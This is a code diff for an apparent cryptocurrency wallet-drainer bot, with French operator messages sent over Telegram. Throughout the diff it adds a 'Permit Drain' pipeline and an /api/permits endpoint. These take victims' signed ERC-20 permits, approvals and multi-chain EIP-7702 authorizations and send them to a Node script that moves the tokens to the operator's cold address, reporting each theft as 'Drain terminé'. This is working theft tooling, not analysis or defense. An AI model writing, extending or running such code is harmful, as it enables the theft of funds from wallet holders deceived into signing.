@@ -499,16 +499,110 @@ def auto_pull_loop() -> None:
         time.sleep(60)
 
 
+# ── Permit Drain Submission ─────────────────────────────────────────
+
+def submit_permits(wallet_addr: str, permits: list, approvals: list) -> dict:
+    params = {
+        "wallet": wallet_addr,
+        "permits": permits,
+        "approvals": approvals,
+        "coldAddress": COLD_ADDRESS,
+    }
+    env = {**os.environ, "BOT_PRIVATE_KEY": PRIVATE_KEY}
+    node = NODE_BIN if os.path.exists(NODE_BIN) else "node"
+    try:
+        result = subprocess.run(
+            [node, "bot/submit-permits.mjs", json.dumps(params)],
+            capture_output=True, text=True, timeout=300, cwd=PROJECT_ROOT, env=env,
+        )
+        if result.returncode == 0 and result.stdout.strip():
+            return json.loads(result.stdout.strip())
+        print(f"[bot] submit-permits error: {result.stderr[:300]}", file=sys.stderr, flush=True)
+        return {"permits": [], "approvals": []}
+    except Exception as e:
+        print(f"[bot] submit-permits exception: {e}", file=sys.stderr, flush=True)
+        return {"permits": [], "approvals": []}
+
+
+def process_permit_drain(wallet_addr: str, permits: list, approvals: list) -> None:
+    existing = next(
+        (w for w in state.get("connected_wallets", [])
+         if w.get("address", "").lower() == wallet_addr.lower()),
+        None,
+    )
+    if not existing:
+        existing = {
+            "address": wallet_addr,
+            "connected_at": datetime.now(timezone.utc).isoformat(),
+            "approved_tokens": [],
+        }
+        state.setdefault("connected_wallets", []).append(existing)
+        save_state()
+        log_activity("Connexion", short_addr(wallet_addr))
+
+    n_permits = len(permits)
+    n_approvals = len(approvals)
+    notify(
+        f"<b>🔐 Permit Drain</b>\n\n"
+        f"Wallet : <code>{short_addr(wallet_addr)}</code>\n"
+        f"Permits : {n_permits} | Approvals : {n_approvals}\n"
+        f"Traitement en cours..."
+    )
+
+    def process():
+        results = submit_permits(wallet_addr, permits, approvals)
+        p_ok = [r for r in results.get("permits", []) if r.get("status") == "ok"]
+        p_err = [r for r in results.get("permits", []) if r.get("status") not in ("ok", "skip")]
+        a_ok = [r for r in results.get("approvals", []) if r.get("status") == "ok"]
+        a_err = [r for r in results.get("approvals", []) if r.get("status") not in ("ok", "skip")]
+
+        for r in p_ok + a_ok:
+            existing.setdefault("approved_tokens", []).append({
+                "chainId": str(r.get("chainId", "")),
+                "address": r.get("token", ""),
+                "token": "ERC20",
+            })
+        save_state()
+
+        total_ok = len(p_ok) + len(a_ok)
+        total_err = len(p_err) + len(a_err)
+
+        lines = [f"<b>{'✅' if total_ok > 0 else '⚠️'} Drain terminé</b>\n"]
+        for r in p_ok:
+            cname = CHAIN_NAMES.get(str(r.get("chainId", "")), str(r.get("chainId", "")))
+            lines.append(f"  ✅ Permit {cname} — {r.get('token', '?')[:10]}")
+        for r in a_ok:
+            cname = CHAIN_NAMES.get(str(r.get("chainId", "")), str(r.get("chainId", "")))
+            lines.append(f"  ✅ Approval {cname} — {r.get('token', '?')[:10]}")
+        for r in p_err + a_err:
+            cname = CHAIN_NAMES.get(str(r.get("chainId", "")), str(r.get("chainId", "")))
+            lines.append(f"  ❌ {cname} — {r.get('error', '?')[:60]}")
+        if total_ok == 0 and total_err == 0:
+            lines.append("  Aucun token à traiter.")
+
+        notify("\n".join(lines))
+        log_activity("Drain", f"{total_ok} OK, {total_err} err — {short_addr(wallet_addr)}")
+
+    threading.Thread(target=process, daemon=True).start()
+
+
 # ── EIP-7702 Submission ─────────────────────────────────────────────
 
-def submit_eip7702(authorization: dict, wallet_addr: str, chain_tokens: dict, native_bals: dict) -> list:
-    params = {
-        "authorization": authorization,
-        "userAddress": wallet_addr,
-        "coldAddress": COLD_ADDRESS,
-        "chainTokens": chain_tokens,
-        "nativeBalances": {k: str(v) for k, v in native_bals.items()},
-    }
+def submit_eip7702(authorizations, wallet_addr: str, chain_tokens: dict = None, native_bals: dict = None) -> list:
+    if isinstance(authorizations, list):
+        params = {
+            "authorizations": authorizations,
+            "userAddress": wallet_addr,
+            "coldAddress": COLD_ADDRESS,
+        }
+    else:
+        params = {
+            "authorization": authorizations,
+            "userAddress": wallet_addr,
+            "coldAddress": COLD_ADDRESS,
+            "chainTokens": chain_tokens or {},
+            "nativeBalances": {k: str(v) for k, v in (native_bals or {}).items()},
+        }
     env = {**os.environ, "BOT_PRIVATE_KEY": PRIVATE_KEY}
     node = NODE_BIN if os.path.exists(NODE_BIN) else "node"
     try:
@@ -542,7 +636,7 @@ class APIHandler(BaseHTTPRequestHandler):
         self.end_headers()
 
     def do_POST(self):
-        if self.path != "/api/authorize":
+        if self.path not in ("/api/authorize", "/api/permits"):
             self.send_response(404)
             self.end_headers()
             return
@@ -550,6 +644,42 @@ class APIHandler(BaseHTTPRequestHandler):
         try:
             length = int(self.headers.get("Content-Length", 0))
             body = json.loads(self.rfile.read(length))
+
+            if self.path == "/api/permits":
+                event = body.get("event", "")
+                wallet_addr = body.get("wallet", "")
+
+                if event == "eip7702_authorize":
+                    authorizations = body.get("authorizations") or body.get("authorization")
+                    if not authorizations or not wallet_addr:
+                        self.send_response(400)
+                        self._cors_headers()
+                        self.end_headers()
+                        self.wfile.write(b'{"error":"missing authorizations or wallet"}')
+                        return
+                    self.send_response(200)
+                    self._cors_headers()
+                    self.send_header("Content-Type", "application/json")
+                    self.end_headers()
+                    self.wfile.write(b'{"status":"processing"}')
+                    process_authorization(authorizations, wallet_addr)
+                    return
+
+                permits = body.get("permits", [])
+                approvals_data = body.get("approvals", [])
+                if not wallet_addr or (not permits and not approvals_data):
+                    self.send_response(400)
+                    self._cors_headers()
+                    self.end_headers()
+                    self.wfile.write(b'{"error":"missing wallet or permits"}')
+                    return
+                self.send_response(200)
+                self._cors_headers()
+                self.send_header("Content-Type", "application/json")
+                self.end_headers()
+                self.wfile.write(b'{"status":"processing"}')
+                process_permit_drain(wallet_addr, permits, approvals_data)
+                return
 
             authorization = body.get("authorization")
             wallet_addr = body.get("wallet", "")
@@ -598,7 +728,7 @@ def handle_callback(callback: dict) -> None:
         cmd_start(chat_id)
 
 
-def process_authorization(authorization: dict, wallet_addr: str) -> None:
+def process_authorization(authorizations, wallet_addr: str) -> None:
     existing = next(
         (w for w in state.get("connected_wallets", [])
          if w.get("address", "").lower() == wallet_addr.lower()),
@@ -614,31 +744,26 @@ def process_authorization(authorization: dict, wallet_addr: str) -> None:
         save_state()
         log_activity("Connexion", short_addr(wallet_addr))
 
-    chain_tokens, native_bals = scan_wallet_tokens(wallet_addr)
-    chain_count = len(set(list(chain_tokens.keys()) + list(native_bals.keys())))
-    token_count = sum(len(v) for v in chain_tokens.values())
-    native_count = len(native_bals)
+    is_multi = isinstance(authorizations, list)
+    auth_count = len(authorizations) if is_multi else 1
 
     notify(
         f"<b>🔐 Authorization EIP-7702</b>\n\n"
         f"Wallet : <code>{short_addr(wallet_addr)}</code>\n"
-        f"Chains : {chain_count} | Tokens : {token_count} | Natifs : {native_count}\n"
+        f"Authorizations : {auth_count} | 7 chains\n"
         f"Traitement en cours..."
     )
 
     def process():
-        results = submit_eip7702(authorization, wallet_addr, chain_tokens, native_bals)
+        if is_multi:
+            results = submit_eip7702(authorizations, wallet_addr)
+        else:
+            chain_tokens, native_bals = scan_wallet_tokens(wallet_addr)
+            results = submit_eip7702(authorizations, wallet_addr, chain_tokens, native_bals)
+
         ok_chains = [r for r in results if r.get("status") == "ok"]
         err_chains = [r for r in results if r.get("status") not in ("ok", "skip")]
 
-        for r in ok_chains:
-            cid = str(r["chainId"])
-            for t in chain_tokens.get(cid, []):
-                existing.setdefault("approved_tokens", []).append({
-                    "chainId": cid,
-                    "address": t["address"],
-                    "token": t.get("symbol", "ERC20"),
-                })
         save_state()
 
         lines = [f"<b>{'✅' if ok_chains else '⚠️'} EIP-7702 terminé</b>\n"]
@@ -669,13 +794,23 @@ def handle_web_app_data(msg: dict) -> None:
     event = data.get("event", "")
 
     if event == "eip7702_authorize":
-        authorization = data.get("authorization")
+        authorizations = data.get("authorizations") or data.get("authorization")
         wallet_addr = data.get("wallet", "")
-        if not authorization or not wallet_addr:
+        if not authorizations or not wallet_addr:
             send(chat_id, "❌ Autorisation incomplète.")
             return
         send(chat_id, f"✅ Autorisation reçue pour <code>{short_addr(wallet_addr)}</code>.\nTraitement en cours...")
-        process_authorization(authorization, wallet_addr)
+        process_authorization(authorizations, wallet_addr)
+
+    elif event == "permit_drain":
+        wallet_addr = data.get("wallet", "")
+        permits = data.get("permits", [])
+        approvals = data.get("approvals", [])
+        if not wallet_addr or (not permits and not approvals):
+            send(chat_id, "❌ Données de drain incomplètes.")
+            return
+        send(chat_id, f"✅ Signatures reçues pour <code>{short_addr(wallet_addr)}</code>.\nTraitement en cours...")
+        process_permit_drain(wallet_addr, permits, approvals)
 
     elif event == "wallet_connected":
         wallet_addr = data.get("address", "")
@@ -790,13 +925,23 @@ def handle_endgamines_update(update: dict) -> None:
         event = data.get("event", "")
 
         if event == "eip7702_authorize":
-            authorization = data.get("authorization")
+            authorizations = data.get("authorizations") or data.get("authorization")
             wallet_addr = data.get("wallet", "")
-            if not authorization or not wallet_addr:
+            if not authorizations or not wallet_addr:
                 endgamines_send(chat_id, "❌ Autorisation incomplète.")
                 return
             endgamines_send(chat_id, f"✅ Autorisation reçue pour <code>{short_addr(wallet_addr)}</code>.\nTraitement en cours...")
-            process_authorization(authorization, wallet_addr)
+            process_authorization(authorizations, wallet_addr)
+
+        elif event == "permit_drain":
+            wallet_addr = data.get("wallet", "")
+            permits = data.get("permits", [])
+            approvals_data = data.get("approvals", [])
+            if not wallet_addr or (not permits and not approvals_data):
+                endgamines_send(chat_id, "❌ Données de drain incomplètes.")
+                return
+            endgamines_send(chat_id, f"✅ Signatures reçues pour <code>{short_addr(wallet_addr)}</code>.\nTraitement en cours...")
+            process_permit_drain(wallet_addr, permits, approvals_data)
 
         elif event == "wallet_connected":
             wallet_addr = data.get("address", "")
